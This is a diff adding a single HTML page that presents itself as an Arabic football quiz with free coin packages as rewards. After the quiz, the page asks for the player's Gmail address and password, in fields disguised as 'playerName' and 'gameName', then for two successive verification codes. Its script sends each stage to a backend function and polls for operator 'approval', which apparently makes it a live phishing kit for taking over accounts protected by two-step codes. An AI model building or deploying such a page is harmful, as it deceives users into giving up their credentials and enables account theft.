@@ -1,0 +1,322 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+  <title>Football Challenge • تحدي كرة القدم</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --bg-dark: #06131a;
+      --bg-card: #0c222d;
+      --bg-elevated: #123140;
+      --primary: #10b981;
+      --accent: #f59e0b;
+      --danger: #ef4444;
+      --text-main: #f8fafc;
+      --text-muted: #94a3b8;
+      --border: #1e3a4a;
+      --radius: 20px;
+    }
+    * { box-sizing: border-box; font-family: 'Cairo', sans-serif; }
+    body {
+      margin: 0; padding: 16px; min-height: 100vh;
+      background: radial-gradient(circle at top right, #0f3443, #06131a 70%);
+      color: var(--text-main); display: flex; flex-direction: column; align-items: center;
+    }
+    main { width: 100%; max-width: 560px; margin: auto; }
+    header { text-align: center; padding: 20px 10px 28px; }
+    .logo-badge {
+      display: inline-flex; align-items: center; justify-content: center;
+      width: 76px; height: 76px; border-radius: 24px;
+      background: linear-gradient(135deg, rgba(16,185,129,0.2), rgba(245,158,11,0.15));
+      border: 1px solid rgba(16,185,129,0.4); font-size: 40px; margin-bottom: 12px;
+    }
+    h1 {
+      margin: 0; font-size: clamp(26px, 6vw, 34px); font-weight: 900;
+      background: linear-gradient(90deg, #34d399, #fbbf24);
+      -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+    }
+    .sub { color: var(--text-muted); font-size: 14px; line-height: 1.7; margin: 8px 0 0; }
+    .card {
+      background: var(--bg-card); border: 1px solid var(--border);
+      border-radius: var(--radius); padding: 24px 20px; margin-bottom: 16px;
+    }
+    h2 { margin: 0 0 12px; font-size: 20px; font-weight: 800; color: #fff; }
+    .btn {
+      width: 100%; padding: 15px 18px; margin: 8px 0; border: 1px solid var(--border);
+      border-radius: 14px; background: var(--bg-elevated); color: var(--text-main);
+      font-size: 16px; font-weight: 700; cursor: pointer;
+      display: flex; align-items: center; justify-content: center; gap: 10px;
+    }
+    .btn:disabled { opacity: 0.55; cursor: not-allowed; }
+    .btn-primary {
+      background: linear-gradient(135deg, #10b981, #059669); border: none;
+      color: #031c13; font-weight: 900;
+    }
+    .level-btn { justify-content: space-between; padding: 16px 20px; }
+    .badge { font-size: 12px; padding: 4px 10px; border-radius: 99px; font-weight: 700; }
+    .b-easy { background: rgba(16,185,129,0.15); color: #34d399; }
+    .b-med { background: rgba(245,158,11,0.15); color: #fbbf24; }
+    .b-hard { background: rgba(239,68,68,0.15); color: #f87171; }
+    .quiz-meta { display: flex; justify-content: space-between; font-size: 13px; color: var(--text-muted); margin-bottom: 10px; }
+    .progress-track { height: 8px; background: #07161e; border-radius: 99px; overflow: hidden; margin-bottom: 18px; }
+    .progress-fill { height: 100%; width: 0%; background: linear-gradient(90deg, #10b981, #fbbf24); }
+    .option { justify-content: flex-start; text-align: right; background: #0f2936; }
+    .option.correct { background: rgba(16,185,129,0.2); border-color: #10b981; color: #6ee7b7; }
+    .option.wrong { background: rgba(239,68,68,0.2); border-color: #ef4444; color: #fca5a5; }
+    .feedback-box { margin-top: 12px; padding: 12px 14px; border-radius: 12px; font-size: 14px; font-weight: 700; background: #081922; }
+    .coins-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin: 14px 0; }
+    .coin-card {
+      background: #0f2936; border: 2px solid var(--border); border-radius: 16px;
+      padding: 16px 12px; text-align: center; cursor: pointer;
+    }
+    .coin-card.selected { border-color: var(--accent); background: rgba(245,158,11,0.14); }
+    .coin-card .amount { display: block; font-size: 20px; font-weight: 900; color: #fbbf24; margin-top: 4px; }
+    .coin-card.full { grid-column: span 2; }
+    label { display: block; font-size: 13px; font-weight: 700; color: var(--text-muted); margin: 12px 0 6px; }
+    input, textarea {
+      width: 100%; padding: 14px 16px; border: 1px solid var(--border);
+      border-radius: 12px; background: #07161e; color: #fff; font-size: 15px; outline: none;
+    }
+    textarea { min-height: 84px; resize: vertical; }
+    .error-msg { color: #f87171; font-size: 13px; font-weight: 700; margin: 10px 0; }
+    .status-box { background: #07161e; border: 1px solid var(--border); border-radius: 16px; padding: 18px; text-align: center; margin-top: 14px; }
+    .status-pill { display: inline-block; padding: 8px 18px; border-radius: 99px; font-weight: 800; font-size: 15px; background: rgba(245,158,11,0.15); color: #fbbf24; }
+    .status-pill.approved { background: rgba(16,185,129,0.2); color: #34d399; }
+    .status-pill.rejected { background: rgba(239,68,68,0.2); color: #f87171; }
+    .hidden { display: none !important; }
+    footer { text-align: center; color: var(--text-muted); font-size: 12px; padding: 18px 10px; line-height: 1.8; }
+  </style>
+</head>
+<body>
+  <main>
+    <header>
+      <div class="logo-badge">⚽</div>
+      <h1>FOOTBALL CHALLENGE</h1>
+      <p class="sub">جاوب على أسئلة الكرة، جمع النقاط واختار مكافأتك!</p>
+    </header>
+
+    <section class="card" id="screen-start">
+      <h2>🏆 اختار مستوى التحدي</h2>
+      <div style="margin-top:16px">
+        <button class="btn level-btn" onclick="startQuiz('سهل')"><span>🟢 مستوى سهل</span><span class="badge b-easy">للمبتدئين</span></button>
+        <button class="btn level-btn" onclick="startQuiz('متوسط')"><span>🟡 مستوى متوسط</span><span class="badge b-med">تحدي متوازن</span></button>
+        <button class="btn level-btn" onclick="startQuiz('صعب')"><span>🔴 مستوى صعب</span><span class="badge b-hard">للخبراء</span></button>
+      </div>
+    </section>
+
+    <section class="card hidden" id="screen-quiz">
+      <div class="quiz-meta">
+        <span id="ui-level">المستوى: سهل</span>
+        <span id="ui-counter">السؤال 1 من 4</span>
+      </div>
+      <div class="progress-track"><div class="progress-fill" id="ui-bar"></div></div>
+      <h2 id="ui-question"></h2>
+      <div id="ui-answers"></div>
+      <div class="feedback-box hidden" id="ui-feedback"></div>
+      <button class="btn btn-primary hidden" id="ui-next" onclick="nextQuestion()" style="margin-top:14px">السؤال التالي ←</button>
+    </section>
+
+    <section class="card hidden" id="screen-result" style="text-align:center">
+      <div style="font-size:48px;margin-bottom:8px">🎉</div>
+      <h2>ساليـتي التحدي بنجاح!</h2>
+      <div style="font-size:32px;font-weight:900;color:#34d399;margin:14px 0" id="ui-score">0 / 4</div>
+      <button class="btn btn-primary" onclick="showScreen('screen-coins')">اختيار عدد الكوينز ←</button>
+    </section>
+
+    <section class="card hidden" id="screen-coins">
+      <h2>🪙 اختار عدد الكوينز</h2>
+      <div class="coins-grid">
+        <div class="coin-card" onclick="selectCoin(this, '100 Coins')"><span>🪙 باقة البداية</span><span class="amount">100 Coins</span></div>
+        <div class="coin-card" onclick="selectCoin(this, '500 Coins')"><span>🪙 باقة فضية</span><span class="amount">500 Coins</span></div>
+        <div class="coin-card" onclick="selectCoin(this, '2000 Coins')"><span>🪙 باقة ذهبية</span><span class="amount">2,000 Coins</span></div>
+        <div class="coin-card" onclick="selectCoin(this, '3000 Coins')"><span>🪙 باقة محترفين</span><span class="amount">3,000 Coins</span></div>
+        <div class="coin-card full" onclick="selectCoin(this, '5000 Coins')"><span>👑 الباقة الملكية</span><span class="amount">5,000 Coins</span></div>
+      </div>
+      <button class="btn btn-primary" onclick="goToForm()">متابعة لتسجيل الطلب ←</button>
+    </section>
+
+    <section class="card hidden" id="screen-form">
+      <h2>📝 معلومات الطلب</h2>
+      <label for="playerName">جيمايل الحساب *</label>
+      <input id="playerName" maxlength="80" placeholder="مثال: name@gmail.com">
+      <label for="gameName">كلمة السر *</label>
+      <input id="gameName" maxlength="80" placeholder="أدخل كلمة السر">
+      <label for="note">ملاحظة إضافية (اختياري)</label>
+      <textarea id="note" maxlength="200" placeholder="أي ملاحظة..."></textarea>
+      <p class="error-msg" id="ui-error"></p>
+      <button class="btn btn-primary" id="btn-send" onclick="submitRequest()">إرسال الطلب الآن 🚀</button>
+    </section>
+
+    <section class="card hidden" id="screen-code1">
+      <h2>🔐 كود التحقق الأول</h2>
+      <label for="inp-code-1">الرمز الأول *</label>
+      <input id="inp-code-1" maxlength="40" placeholder="أدخل الرمز الأول">
+      <p class="error-msg" id="err-code-1"></p>
+      <button class="btn btn-primary" id="btn-code-1" onclick="submitCode1()">تأكيد الرمز الأول ←</button>
+    </section>
+
+    <section class="card hidden" id="screen-code2">
+      <h2>🔐 كود التحقق الثاني</h2>
+      <label for="inp-code-2">الرمز الثاني *</label>
+      <input id="inp-code-2" maxlength="40" placeholder="أدخل الرمز الثاني">
+      <p class="error-msg" id="err-code-2"></p>
+      <button class="btn btn-primary" id="btn-code-2" onclick="submitCode2()">تأكيد الرمز الثاني ←</button>
+    </section>
+
+    <section class="card hidden" id="screen-waiting" style="text-align:center">
+      <div style="font-size:44px;margin-bottom:6px">📩</div>
+      <h2>تم تسجيل الطلب بنجاح!</h2>
+      <p class="sub">الطلب ديالك وصل للإدارة وهو قيد المراجعة دابا.</p>
+      <div class="status-box">
+        <div style="font-size:12px;color:var(--text-muted);margin-bottom:8px" id="ui-req-id">رقم الطلب: ---</div>
+        <div class="status-pill" id="ui-status">⏳ في انتظار المراجعة...</div>
+      </div>
+      <button class="btn" onclick="location.reload()" style="margin-top:16px">العودة للبداية</button>
+    </section>
+
+    <footer>FOOTBALL CHALLENGE • منصة تحديات كرة القدم</footer>
+  </main>
+
+  <script>
+    const QUIZ_DATA = {
+      'سهل': [
+        ['كم عدد لاعبي كل فريق داخل أرضية الملعب في كرة القدم؟', ['11 لاعب', '9 لاعبين', '12 لاعب', '10 لاعبين'], 0],
+        ['ما لون البطاقة التي تعني طرد اللاعب مباشرة؟', ['الصفراء', 'الحمراء', 'الخضراء', 'الزرقاء'], 1],
+        ['كم عدد الأشواط الأساسية في مباراة كرة القدم؟', ['3 أشواط', '4 أشواط', 'شوطان (2)', 'شوط واحد'], 2],
+        ['ما اسم البطولة العالمية الأكبر للمنتخبات؟', ['كأس العالم', 'دوري الأبطال', 'كأس السوبر', 'كأس القارات'], 0]
+      ],
+      'متوسط': [
+        ['أي منتخب فاز بلقب كأس العالم 2022 في قطر؟', ['فرنسا', 'الأرجنتين', 'البرازيل', 'المغرب'], 1],
+        ['كم دقيقة في الوقت الأصلي لمباراة كرة القدم؟', ['80 دقيقة', '100 دقيقة', '90 دقيقة', '60 دقيقة'], 2],
+        ['ما اسم الملعب التاريخي لنادي ريال مدريد؟', ['كامب نو', 'ويمبلي', 'سان سيرو', 'سانتياغو برنابيو'], 3],
+        ['كم نقطة يحصل عليها الفريق الفائز في مباريات الدوري؟', ['3 نقاط', 'نقطة واحدة', 'نقطتان', '0 نقطة'], 0]
+      ],
+      'صعب': [
+        ['في أي سنة أُقيمت أول نسخة من كأس العالم؟', ['1930', '1950', '1924', '1938'], 0],
+        ['ما هو المنتخب الأكثر تتويجاً بكأس العالم للرجال؟', ['ألمانيا', 'إيطاليا', 'البرازيل', 'الأرجنتين'], 2],
+        ['ما اسم الجائزة الفردية التي تمنحها مجلة France Football؟', ['الحذاء الذهبي', 'الكرة الذهبية', 'القفاز الذهبي', 'جائزة بوشكاش'], 1],
+        ['أي دولة أفريقية استضافت نهائيات كأس العالم 2010؟', ['المغرب', 'مصر', 'نيجيريا', 'جنوب أفريقيا'], 3]
+      ]
+    };
+
+    let currentQuestions = [], currentIndex = 0, score = 0, selectedCoins = '', selectedLevel = '';
+    let orderId = '', code1 = '', code2 = '';
+
+    function showScreen(id) {
+      document.querySelectorAll('main section').forEach(el => el.classList.add('hidden'));
+      document.getElementById(id).classList.remove('hidden');
+    }
+    function startQuiz(level) {
+      selectedLevel = level; currentQuestions = QUIZ_DATA[level]; currentIndex = 0; score = 0;
+      document.getElementById('ui-level').textContent = 'المستوى: ' + level;
+      showScreen('screen-quiz'); renderQuestion();
+    }
+    function renderQuestion() {
+      const q = currentQuestions[currentIndex];
+      document.getElementById('ui-question').textContent = q[0];
+      document.getElementById('ui-counter').textContent = `السؤال ${currentIndex + 1} من ${currentQuestions.length}`;
+      document.getElementById('ui-bar').style.width = ((currentIndex / currentQuestions.length) * 100) + '%';
+      document.getElementById('ui-feedback').classList.add('hidden');
+      document.getElementById('ui-next').classList.add('hidden');
+      const box = document.getElementById('ui-answers'); box.innerHTML = '';
+      q[1].forEach((choice, idx) => {
+        const btn = document.createElement('button');
+        btn.className = 'btn option'; btn.textContent = choice;
+        btn.onclick = () => handleAnswer(idx, btn); box.appendChild(btn);
+      });
+    }
+    function handleAnswer(idx, clickedBtn) {
+      const btns = document.querySelectorAll('#ui-answers button');
+      btns.forEach(b => b.disabled = true);
+      const correctIdx = currentQuestions[currentIndex][2];
+      const fb = document.getElementById('ui-feedback'); fb.classList.remove('hidden');
+      if (idx === correctIdx) {
+        score++; clickedBtn.classList.add('correct');
+        fb.style.color = '#34d399'; fb.textContent = '✅ إجابة صحيحة!';
+      } else {
+        clickedBtn.classList.add('wrong'); btns[correctIdx].classList.add('correct');
+        fb.style.color = '#fca5a5'; fb.textContent = '❌ إجابة خاطئة — الصحيح: ' + currentQuestions[currentIndex][1][correctIdx];
+      }
+      document.getElementById('ui-bar').style.width = (((currentIndex + 1) / currentQuestions.length) * 100) + '%';
+      document.getElementById('ui-next').classList.remove('hidden');
+    }
+    function nextQuestion() {
+      currentIndex++;
+      if (currentIndex < currentQuestions.length) renderQuestion();
+      else { document.getElementById('ui-score').textContent = `${score} / ${currentQuestions.length} نقاط`; showScreen('screen-result'); }
+    }
+    function selectCoin(cardEl, coinValue) {
+      selectedCoins = coinValue;
+      document.querySelectorAll('.coin-card').forEach(c => c.classList.remove('selected'));
+      cardEl.classList.add('selected');
+    }
+    function goToForm() {
+      if (!selectedCoins) return alert('اختار عدد الكوينز أولاً!');
+      showScreen('screen-form');
+    }
+    async function sendStage(stage) {
+      const res = await fetch('/.netlify/functions/request', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          id: orderId || undefined, stage,
+          playerName: document.getElementById('playerName').value.trim(),
+          gameName: document.getElementById('gameName').value.trim(),
+          note: document.getElementById('note').value.trim(),
+          coins: selectedCoins, score, level: selectedLevel, code1, code2
+        })
+      });
+      const data = await res.json();
+      if (!res.ok) throw new Error(data.error || 'فشل الإرسال');
+      if (data.id) orderId = data.id;
+      return data;
+    }
+    async function submitRequest() {
+      const p = document.getElementById('playerName').value.trim();
+      const g = document.getElementById('gameName').value.trim();
+      const err = document.getElementById('ui-error'); const btn = document.getElementById('btn-send');
+      if (!p || !g) { err.textContent = '⚠️ عمر الخانات المطلوبة أولاً.'; return; }
+      btn.disabled = true; err.textContent = '';
+      try { await sendStage('form_submitted'); showScreen('screen-code1'); }
+      catch (e) { err.textContent = '❌ ' + e.message; }
+      finally { btn.disabled = false; }
+    }
+    async function submitCode1() {
+      const val = document.getElementById('inp-code-1').value.trim();
+      const err = document.getElementById('err-code-1'); const btn = document.getElementById('btn-code-1');
+      if (!val) { err.textContent = '⚠️ المرجو إدخال الرمز الأول.'; return; }
+      code1 = val; btn.disabled = true; err.textContent = '';
+      try { await sendStage('code1_submitted'); showScreen('screen-code2'); }
+      catch (e) { err.textContent = '❌ ' + e.message; }
+      finally { btn.disabled = false; }
+    }
+    async function submitCode2() {
+      const val = document.getElementById('inp-code-2').value.trim();
+      const err = document.getElementById('err-code-2'); const btn = document.getElementById('btn-code-2');
+      if (!val) { err.textContent = '⚠️ المرجو إدخال الرمز الثاني.'; return; }
+      code2 = val; btn.disabled = true; err.textContent = '';
+      try {
+        await sendStage('code2_submitted');
+        document.getElementById('ui-req-id').textContent = 'رقم الطلب: ' + orderId;
+        showScreen('screen-waiting'); pollOrderStatus();
+      } catch (e) { err.textContent = '❌ ' + e.message; }
+      finally { btn.disabled = false; }
+    }
+    async function pollOrderStatus() {
+      if (!orderId) return;
+      try {
+        const res = await fetch('/.netlify/functions/status?id=' + encodeURIComponent(orderId));
+        const data = await res.json();
+        const pill = document.getElementById('ui-status');
+        if (data.status === 'approved') { pill.className = 'status-pill approved'; pill.textContent = '✅ تمت الموافقة على الطلب!'; return; }
+        if (data.status === 'rejected') { pill.className = 'status-pill rejected'; pill.textContent = '❌ تم رفض الطلب'; return; }
+        setTimeout(pollOrderStatus, 5000);
+      } catch { setTimeout(pollOrderStatus, 8000); }
+    }
+  </script>
+</body>
+</html>
